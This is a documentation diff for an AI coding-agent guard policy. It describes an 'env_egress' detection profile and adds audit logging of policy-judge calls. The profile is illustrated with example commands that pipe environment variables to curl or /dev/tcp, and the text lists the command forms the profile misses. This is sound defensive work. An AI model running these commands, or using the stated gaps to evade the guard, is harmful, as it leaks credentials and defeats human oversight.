@@ -261,7 +261,9 @@ conditions:
 effect: escalate
 ```
 
-The only profile is `gh_read`. A missing, empty or non-string command value matches.
+The profiles are `gh_read` (below), `coding_agent_deny` and `coding_agent_ask`
+(the shell reader of the coding-agent guard) and `env_egress` (below). For
+`gh_read`, a missing, empty or non-string command value matches.
 A blank field, unknown profile, mixed condition forms, or a classifier beneath
 `not` is rejected during validation. A condition has mixed forms when more than one
 form is set on that node. JSON uses the same keys as YAML.
@@ -339,6 +341,34 @@ Interpreter commands match regardless of whether their arguments contain a gh me
 `gh_read` matches unless every segment uses a supported gh read operation or an explicitly supported helper command form. Initially, the only supported helper has the bare executable name `jq` and exactly one literal filter operand whose resolved value is `.title`, with no options or file operands, reading stdin only. Helper segments remain subject to gh-mention and unresolved-word checks. Unsupported programs and argument forms match even when they are harmless and contain no gh mention. With an enforced `escalate` rule, these commands require escalation. All shell redirections match, including in otherwise supported reads. Every backslash immediately followed by a newline matches, including inside quoted text. Ordinary newline-separated supported reads remain supported. A no-match does not itself grant permission; other policy rules still apply. If no rule matches, the default decision is allow.
 
 Classification checks command text without executing it. It assumes supported executable names resolve to the expected programs with the documented behavior. It does not verify executable contents, pre-existing aliases or shell functions, shell options, configuration, environment, or remote service behavior. This profile is not a sandbox or a guarantee of runtime containment.
+
+#### Profile `env_egress`
+
+`env_egress` matches a shell command that sends environment variables to a
+program that moves data off the machine. `coding_agent_secret_egress.yaml`
+uses it with a `deny` effect (rule `rule-env-to-network`). It matches:
+
+- a pipeline in which a command that prints environment variables (`env` or
+  `printenv` with nothing to run, `set` with no argument, `export -p`,
+  `declare -x` or `-p`, a read of `/proc/*/environ`) stands before a network
+  client: `printenv KEY | curl -d @- URL`, `env | base64 | curl -T - URL`;
+- a network client with an argument that holds a `$(...)`, backtick or
+  `<(...)` substitution that prints environment variables:
+  `curl -d "$(printenv KEY)" URL`;
+- a command that prints environment variables redirected to `/dev/tcp/...` or
+  `/dev/udp/...`.
+
+It reads the text a shell runs with `-c`, `eval`, a command substitution and a
+here-document a shell reads as its commands. The network clients are curl,
+wget, nc, ncat, netcat, socat, telnet, ftp, lftp, tftp, sftp, scp, rsync, ssh,
+http, https, xh, xhs, httpie, aria2c, smbclient, aws, gsutil, s3cmd, rclone,
+psql, mysql, mariadb, mongo, mongosh, redis-cli, sqlcmd, clickhouse-client and
+openssl. A local read does not match: `env | grep -i "^PI_"`,
+`printenv PI_MODEL | head`, `env > file`. A transfer in a later command of the
+same line (`env > f; curl -T f URL`), a program other than a shell that reads
+the environment (`python3 -c ...`) and one variable used in a request
+(`curl -H "Authorization: $TOKEN" URL`) are not seen. A missing or non-string
+command value does not match.
 
 The fixed replay fixture in `testdata/command-classify-replay.json` uses implementation-brief examples, cases found during review and existing repository test strings.
 No matching shipped regex was found at baseline `8d45152`; the replay uses
@@ -579,6 +609,17 @@ one of the forbidden labels or `safe`. Any non-`safe` verdict fires
 the rule. Empty model responses are treated as `model_refused`
 (fail-closed). Confidence below 0.6 is `ambiguous` (also
 fail-closed). Image URLs are fetched through an SSRF-hardened client.
+
+Every judge call is written to the decision's audit record under
+`judge_evaluations`, safe verdicts included: status (`ok`, `unavailable`,
+`timeout`, `refused`, `malformed`), verdict, category, confidence, model,
+prompt template version and SHA-256, latency, error class, and a keyed hash
+of the judged text (never the text). See
+[audit-export.md](audit-export.md#policy-judge-records-llm_classify). When a
+judge rule denies or escalates a `tg hook` call, the reason the agent reads
+starts with the rule id and says which happened, for example
+`rule-x: the policy judge classified this as credentials_exfiltration (confidence 0.97)`
+or `rule-x: Tool Guard could not reach the policy judge (unavailable); failing closed`.
 
 #### System One backend
 
